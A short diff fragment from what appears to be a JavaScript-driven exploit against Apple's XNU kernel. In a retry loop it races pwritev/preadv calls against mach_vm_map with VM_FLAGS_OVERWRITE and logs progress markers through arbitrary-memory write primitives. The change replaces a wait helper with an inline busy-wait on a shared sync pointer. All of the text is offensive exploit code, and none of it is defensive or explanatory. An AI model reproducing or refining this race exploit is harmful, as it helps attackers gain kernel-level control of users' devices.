@@ -799,7 +799,7 @@
       uwrite64(_marker_surface + 0x3F10n, 0x5241433200000000n + (try_idx << 40n)); // "RAC2<try>"
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433300000000n + (try_idx << 40n)); // "RAC3<try>"
-      cmp8_wait_for_change(race_sync_ptr, 1);
+      while (uread64(race_sync_ptr) == 1n);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433400000000n + (try_idx << 40n)); // "RAC4<try>"
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       uwrite64(_marker_surface + 0x3F10n, 0x5241433500000000n + (try_idx << 40n)); // "RAC5<try>"
@@ -848,7 +848,7 @@
     for (let try_idx = 0n; try_idx < 20n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
       preadv(write_fd, iov, 1n, 0x3f00n);
-      cmp8_wait_for_change(race_sync_ptr, 1);
+      while (uread64(race_sync_ptr) == 1n);
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map failed!!!");
